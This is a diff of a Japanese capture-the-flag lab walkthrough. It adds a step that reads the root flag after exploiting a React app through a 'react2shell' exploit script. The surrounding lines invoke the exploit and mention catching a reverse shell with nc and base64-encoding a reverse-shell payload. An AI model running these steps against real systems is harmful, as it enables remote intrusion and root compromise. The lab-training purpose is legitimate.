@@ -85,6 +85,14 @@ python3 ~/exploits/react2shell/exploit.py -t http://box3-react2shell.local:3000 
 > これは想定どおり。ペイン1 の `nc` に接続が返っていれば成功で、`id` で root を確認できる。
 > 任意の b64 は `printf '%s' '<rev-shell>' | base64 -w0` で作れる。
 
+## 4) フラグ回収 → 侵入完了
+ペイン1 の `nc` に返った **root シェル**で、box1/box2 と同じ“お作法”のフラグを読む。
+```bash
+id                     # → uid=0(root) を再確認
+cat /root/root.txt     # → フラグ（CTF 定番。固定ハッシュ）
+```
+→ **フラグゲットで侵入完了。**
+
 ## つまずきポイント
 - **`-t` を付け忘れると既定の `http://hacx.me` を叩く**。必ずラボ内 box3 を `http://` 付きで指定する。
 - スキーム無指定（`-t box3-react2shell.local:3000`）だと `https://` になり繋がらない。`http://` を明記。
